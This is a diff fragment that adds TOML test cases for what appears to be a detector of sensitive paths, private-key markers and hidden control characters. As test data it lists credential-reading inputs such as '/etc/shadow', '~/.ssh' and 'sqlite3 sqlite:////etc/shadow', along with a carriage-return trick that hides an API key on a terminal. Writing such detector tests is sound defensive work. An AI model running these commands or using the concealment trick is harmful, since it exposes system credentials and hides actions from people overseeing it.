+id = "path-kinds"
+[[check.case]]
+text = "/etc/shadow"
+kind = "other"
+expect = "covered"
+[[check.case]]
+text = "~/.ssh"
+kind = "other"
+expect = "covered"
+[[check.case]]
+text = "/etc/hosts"
+kind = "other"
+expect = "clean"
+[[check.case]]
+# The home rule is for captured output only.
+text = "/home/example/private/report"
+kind = "other"
+expect = "clean"
+[[check.case]]
+text = "ls /home/example/private"
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = "cat notes.txt"
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = "ls ~root"
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = "curl -fsSLO https://example.com:8443/apt/repo.key"
+kind = "command"
+expect = "clean"
+[[check.case]]
+text = "sqlite3 sqlite:////etc/shadow"
+kind = "command"
+expect = "covered"
+
+[[check]]
+id = "private-key"
+[[check.case]]
+text = "echo '<<BEGIN-KEY>>' > k"
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = "<<END-KEY>>"
+kind = "other"
+expect = "covered"
+
+[[check]]
+id = "control-views"
+[[check.case]]
+# A carriage return hides the name on a terminal; the text as given still matches.
+text = "api_key=invented-hidden-key\rls          "
+kind = "command"
+expect = "covered"
+[[check.case]]
+text = "ls\u0000"
+kind = "other"
+expect = "failure"
